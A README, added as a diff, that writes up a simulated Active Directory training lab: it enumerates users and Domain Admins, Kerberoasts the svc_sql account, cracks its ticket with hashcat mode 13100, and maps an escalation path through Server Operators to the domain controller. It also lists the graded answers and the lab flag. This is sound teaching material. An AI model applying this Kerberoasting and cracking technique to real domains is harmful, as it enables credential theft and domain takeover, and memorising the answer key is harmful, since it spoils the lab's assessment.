@@ -1,0 +1,418 @@
+# Active Directory Lab 10 — Finding the Path to Domain Admin
+
+**TechBiz Security Academy**  
+**Environment:** `root@techbiz-lab` — simulated, safe and legal practice range  
+**Domain:** `TECHBIZ.LOCAL`  
+**Lab result:** **11/11 — Completed**
+
+---
+
+## 1. Lab objective
+
+Enumerate the Active Directory domain, identify a Kerberoastable service account, request its Kerberos service ticket, crack the password offline, and map the escalation path to Domain Admin.
+
+The investigation covers:
+- Domain user enumeration
+- Domain Admin group membership
+- Service Principal Name (SPN) discovery
+- Kerberoasting
+- Offline password cracking with Hashcat
+- Group membership and privilege escalation path analysis
+
+## 2. Enumerate domain users
+
+### Command
+```bash
+enum users
+```
+
+### Output
+```text
+Domain: TECHBIZ.LOCAL
+
+  Administrator
+  a.khan
+  r.malik
+  j.smith
+  svc_sql
+  svc_backup
+
+6 users found.
+```
+
+**Finding:** Six domain users were identified.
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Enumerate domain users
+```
+
+## 3. Identify Domain Admins
+
+### Command
+```bash
+enum groups
+```
+
+### Output
+```text
+Domain Admins:
+
+  Administrator
+  a.khan
+
+>> Two accounts hold full domain control.
+```
+
+### Additional enumeration command
+```bash
+enum admins
+```
+
+### Output
+```text
+Domain Admins:
+
+  Administrator
+  a.khan
+
+>> Two accounts hold full domain control.
+```
+
+**Finding:** The Domain Admins group contains:
+- `Administrator`
+- `a.khan`
+
+Two accounts hold full domain control according to the lab output.
+
+## 4. Find accounts with a Service Principal Name
+
+### Command
+```bash
+spn
+```
+
+### Output
+```text
+ServicePrincipalName search:
+
+  User : svc_sql
+
+  SPN  : MSSQLSvc/db01.techbiz.local:1433
+
+  Group: Server Operators
+
+>> Any domain user can request a ticket for these accounts.
+
+>> The ticket is encrypted with the account password — crackable offline.
+```
+
+**Finding:** The account `svc_sql` has an SPN and is identified as Kerberoastable.
+
+SPN details:
+
+| Field | Value |
+|---|---|
+| Account | `svc_sql` |
+| SPN | `MSSQLSvc/db01.techbiz.local:1433` |
+| Group | `Server Operators` |
+| Service | Microsoft SQL Server |
+| Host | `db01.techbiz.local` |
+| Port | `1433` |
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Find accounts with a Service Principal Name
+```
+
+## 5. Request the service ticket
+
+### Incorrect command attempt
+
+```bash
+keberoast svcc sql
+```
+
+### Output
+```text
+keberoast: command not found. Type 'help'.
+```
+
+The command contained a spelling error and an incorrect account name.
+
+### Correct command
+
+```bash
+kerberoast svc_sql
+```
+
+### Output
+```text
+[*] Requesting TGS for MSSQLSvc/db01.techbiz.local:1433
+
+[+] Ticket received. Hash:
+
+$krb5tgs$23$*svc_sql$TECHBIZ.LOCAL$MSSQLSvc~db01*$a1f9...c4e2
+
+>> Crack it offline: hashcat -m 13100 <hash> rockyou.txt
+```
+
+**Finding:** The lab successfully issued a Kerberos service ticket for `svc_sql`.
+
+The returned hash uses the `$krb5tgs$23$` format.
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Request a service ticket for the SPN account
+```
+
+## 6. Crack the service account password
+
+### Initial incomplete command
+
+```bash
+hashcat -m 13100 <hash>rockyou.txt
+```
+
+### Output
+```text
+Usage: hashcat -m <mode> <hash> rockyou.txt
+```
+
+The command did not provide the required hash and wordlist as separate arguments.
+
+### Correct command
+
+```bash
+hashcat -m 13100 $krb5tgs$23$*svc_sql$TECHBIZ.LOCAL$MSSQLSvc~db01*$a1f9...c4e2 rockyou.txt
+```
+
+### Output
+```text
+hashcat (v6.2.6) starting...
+
+Dictionary cache built: rockyou.txt (14,344,391 words)
+
+$krb5tgs$23$*svc_sql$TECHBIZ.LOCAL$MSSQLSvc~db01*$a1f9...c4e2:Summer2023
+
+Status...........: Cracked
+
+>> svc_sql = Summer2023
+
+[+] Objective complete — Crack the service account password
+```
+
+**Finding:**
+
+| Field | Result |
+|---|---|
+| Service account | `svc_sql` |
+| Hash mode | `13100` |
+| Wordlist | `rockyou.txt` |
+| Hashcat version | `6.2.6` |
+| Password result | `Summer2023` |
+| Status | Cracked |
+
+The service account password was successfully recovered in the simulated lab.
+
+## 7. Map the escalation path to Domain Admin
+
+### Initial command
+```bash
+paths
+```
+
+### Initial output
+```text
+>> Crack the service account first — the path depends on it.
+```
+
+After cracking the service account password, the command was run again.
+
+### Command
+```bash
+paths
+```
+
+### Output
+```text
+ESCALATION PATH
+----------------------------------------------------------
+
+svc_sql  --[MemberOf]-->  Server Operators
+
+Server Operators  --[CanLogOnLocally]-->  DC01
+
+DC01  --[LocalAdmin]-->  Domain Controller
+
+Server Operators can start/stop services on the DC, which is
+equivalent to SYSTEM on the domain controller. From there, Domain
+Admin is not an exploit — it is a consequence of the group membership.
+
+TBS{spn_to_domain_admin}
+```
+
+### Escalation path findings
+
+| Step | Relationship | Meaning |
+|---|---|---|
+| 1 | `svc_sql` → `Server Operators` | Service account belongs to this group |
+| 2 | `Server Operators` → `DC01` | Group can log on locally |
+| 3 | `DC01` → Domain Controller | Local administrator access is indicated |
+
+The lab explains that Server Operators can start and stop services on the domain controller. This capability is described in the lab as equivalent to SYSTEM on that controller.
+
+The privilege path is therefore based on group membership and permissions, rather than a separate software exploit.
+
+**Lab flag:**
+```text
+TBS{spn_to_domain_admin}
+```
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Map the escalation path to Domain Admin
+```
+
+## 8. Graded questions and verified answers
+
+| Question | Answer | Result |
+|---|---|---|
+| Q1. How many users are in the domain? | `6` | Correct |
+| Q2. Which account is Kerberoastable? | `svc_sql` | Correct |
+| Q3. What is the cracked password? | `Summer2023` | Correct |
+| Q4. Which Kerberos attack lets you crack a service account offline? | `kerberoasting` | Correct |
+| Q5. Submit the flag from the path analysis. | `TBS{spn_to_domain_admin}` | Correct |
+
+All five graded questions were accepted.
+
+## 9. Complete command reference
+
+Commands executed during the investigation:
+
+```bash
+# Enumerate domain users
+enum users
+
+# Enumerate domain groups
+enum groups
+
+# Identify domain administrators
+enum admins
+
+# Search for Service Principal Names
+spn
+
+# Incorrect spelling and account attempt
+keberoast svcc sql
+
+# Request the service ticket for svc_sql
+kerberoast svc_sql
+
+# Initial incomplete Hashcat attempt
+hashcat -m 13100 <hash>rockyou.txt
+
+# Crack the returned Kerberos ticket hash
+hashcat -m 13100 $krb5tgs$23$*svc_sql$TECHBIZ.LOCAL$MSSQLSvc~db01*$a1f9...c4e2 rockyou.txt
+
+# Initial path check
+paths
+
+# Display the escalation path after cracking
+paths
+```
+
+Other lab-supported commands:
+
+```bash
+help
+questions
+answer q1 <value>
+qhint q1
+hint
+reset
+```
+
+## 10. Preview — Domain enumeration
+
+| Enumeration item | Result |
+|---|---|
+| Domain | `TECHBIZ.LOCAL` |
+| Total users | 6 |
+| Domain users | `Administrator`, `a.khan`, `r.malik`, `j.smith`, `svc_sql`, `svc_backup` |
+| Domain Admins | `Administrator`, `a.khan` |
+| Kerberoastable account | `svc_sql` |
+| Service group | `Server Operators` |
+
+## 11. Preview — Kerberoasting results
+
+| Item | Evidence |
+|---|---|
+| Service account | `svc_sql` |
+| SPN | `MSSQLSvc/db01.techbiz.local:1433` |
+| Kerberos ticket format | `$krb5tgs$23$` |
+| Hashcat mode | `13100` |
+| Wordlist | `rockyou.txt` |
+| Recovered password | `Summer2023` |
+| Hashcat result | `Cracked` |
+
+## 12. Preview — Privilege escalation path
+
+```text
+TECHBIZ.LOCAL
+      |
+      v
+   svc_sql
+      |
+      | MemberOf
+      v
+Server Operators
+      |
+      | CanLogOnLocally
+      v
+     DC01
+      |
+      | LocalAdmin
+      v
+Domain Controller
+      |
+      v
+Domain-level control path
+```
+
+The path is based on the relationships displayed by the lab's `paths` command. The output describes the Server Operators service-control permissions on the domain controller as equivalent to SYSTEM access.
+
+## 13. Completion evidence
+
+The lab displayed:
+
+```text
+[+] Objective complete — Enumerate domain users
+[+] Objective complete — Identify members of Domain Admins
+[+] Objective complete — Find accounts with a Service Principal Name
+[+] Objective complete — Request a service ticket for the SPN account
+[+] Objective complete — Crack the service account password
+[+] Objective complete — Map the escalation path to Domain Admin
+
+████ LAB COMPLETE ████
+All objectives met and all questions answered.
+Next lab unlocked: Cloud Misconfiguration: Buckets, Roles and Metadata
+```
+
+**Final score:** 11/11
+
+**Flag:**
+```text
+TBS{spn_to_domain_admin}
+```
+
+---
+
+**Lab status: COMPLETED — 11/11**  
+**Next lab unlocked: Cloud Misconfiguration: Buckets, Roles and Metadata**
+
+**Evidence boundary:** This README records the simulated lab output supplied for this task. It does not claim that the recovered credentials or privilege path were tested against a real Active Directory environment.
